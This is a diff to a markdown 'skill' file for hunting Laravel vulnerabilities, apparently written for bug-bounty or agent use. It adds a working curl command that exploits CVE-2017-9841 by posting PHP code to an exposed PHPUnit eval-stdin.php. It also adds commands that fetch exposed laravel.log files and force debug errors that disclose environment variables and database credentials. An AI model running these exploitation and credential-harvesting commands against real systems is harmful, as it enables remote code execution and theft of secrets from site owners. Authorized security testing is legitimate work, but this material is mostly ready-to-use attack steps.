@@ -1,7 +1,7 @@
 ---
 name: hunt-laravel
 description: Hunt Laravel specific vulnerabilities — Debug mode leakage (APP_DEBUG=true exposes full stack trace + env vars), Laravel Telescope/Horizon dashboard unauthorized access, Ignition RCE (CVE-2021-3129), Signed URL manipulation, Queue Worker abuse, mass assignment via Eloquent, deserialization via cookies, .env file exposure. Use when target runs Laravel (PHP) — detected via X-Powered-By, Laravel session cookies, or /storage/ paths.
-sources: hackerone_public, cve_database
+sources: hackerone_public, cve_database, github
 ---
 
 # HUNT-LARAVEL — Laravel Specific Vulnerabilities
@@ -93,6 +93,29 @@ done
 ```
 
 ---
+
+## Phase 3b — PHPUnit RCE (CVE-2017-9841)
+
+Laravel 4.8.28 ~ 5.x often ships `vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php` in production:
+```bash
+curl -d "<?php echo php_uname(); ?>" https://$TARGET/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php
+```
+
+## Phase 3c — Exposed Storage Logs & Debug Mode
+
+Check for exposed Laravel logs and debug endpoints:
+```bash
+# Direct log access
+curl -s "https://$TARGET/storage/logs/laravel.log" | tail -50
+
+# Debug mode — trigger POST to a GET-only route
+curl -X POST "https://$TARGET/any-page" -v
+# If debug mode is on, full stack trace with env vars is shown
+
+# Parameter array trigger
+curl "https://$TARGET/param[]=0"
+# Laravel debug mode shows QueryException with DB credentials
+```
 
 ## Phase 4 — .env File & APP_KEY Exposure
 
